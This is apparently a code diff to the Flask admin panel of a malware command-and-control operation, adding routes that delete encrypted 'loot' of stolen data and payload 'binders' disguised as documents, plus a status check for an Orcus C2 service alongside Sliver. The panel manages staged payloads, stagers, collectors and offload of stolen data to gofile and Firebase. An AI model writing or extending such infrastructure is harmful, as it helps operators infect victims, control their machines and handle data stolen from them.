@@ -50,7 +50,7 @@ PATTERN = re.compile(r"^rbh-[0-9]{8}-[0-9]{4}$")
 LOOT_BUILD_RE = re.compile(r"^rbh-[0-9]{8}-[0-9]{4}$")
 LOOT_SERIAL_RE = re.compile(r"^[0-9A-Fa-f]{8}$")
 LOOT_STAMP_RE = re.compile(r"^[0-9]{8}_[0-9]{6}$")
-FILES = {"stage1.bin", "stage2.bin", "host.exe", "payload.dll", "stager.exe", "manifest.txt", "collector.exe"}
+FILES = {"stage1.bin", "stage2.bin", "host.exe", "payload.dll", "manifest.txt", "collector.exe"}
 BINDER_TYPES = {"pdf", "docx", "xlsx", "pptx", "png", "mp4", "jar"}
 LOOT_MAGIC = b"LOOT01"
 LOOT_NONCE_LEN = 12
@@ -342,6 +342,7 @@ def dashboard():
                            one_liner=one_liner, services={
                                "nginx": active("nginx"),
                                "sliver": active("sliver"),
+        "orcus": active("orcus-c2"),
                                "rotation": active("rbh-rotate.timer"),
                            }, github=github_values(),
                            last_log=strip_warnings(last_log)[-6000:])
@@ -1045,6 +1046,38 @@ def loot_download(build, serial, stamp):
     return resp
 
 
+@app.route("/loot/delete/<build>/<serial>/<stamp>", methods=["POST"])
+@admin_required
+def loot_delete(build, serial, stamp):
+    """Drop one loot blob: local ciphertext, its name cache and the index
+    entry. Remote offload copies (gofile / Firebase) are not touched."""
+    if not (PATTERN.fullmatch(build) and LOOT_SERIAL_RE.fullmatch(serial)
+            and LOOT_STAMP_RE.fullmatch(stamp)):
+        abort(400)
+    key = f"{serial}/{build}/{stamp}"
+    removed = False
+    for path in (LOOT / serial / build / f"{stamp}.loot",
+                 LOOT / serial / build / f"{stamp}.name"):
+        try:
+            path.unlink()
+            removed = True
+        except OSError:
+            pass
+    index = _index_load()
+    if key in index:
+        del index[key]
+        _index_save(index)
+        removed = True
+    for d in (LOOT / serial / build, LOOT / serial):
+        try:
+            d.rmdir()
+        except OSError:
+            pass
+    flash("Loot entry deleted." if removed else "Nothing to delete.",
+          "ok" if removed else "bad")
+    return redirect(url_for("loot"))
+
+
 @app.route("/users", methods=["GET", "POST"])
 @admin_required
 def users_page():
@@ -1272,6 +1305,22 @@ def binders_download(build, fname):
         abort(404)
     return send_file(path, as_attachment=True)
 
+
+@app.route("/binders/delete/<build>/<path:fname>", methods=["POST"])
+@admin_required
+def binders_delete(build, fname):
+    if not PATTERN.fullmatch(build) or not fname or os.path.basename(fname) != fname:
+        abort(400)
+    path = PAYLOAD / build / "binders" / fname
+    resolved = path.resolve()
+    if not str(resolved).startswith(str((PAYLOAD / build / "binders").resolve()) + os.sep):
+        abort(400)
+    try:
+        path.unlink()
+        flash(f"Deleted binder {fname}.", "ok")
+    except OSError:
+        flash(f"Could not delete binder {fname}.", "bad")
+    return redirect(url_for("binders_page"))
 
 
 @app.errorhandler(404)
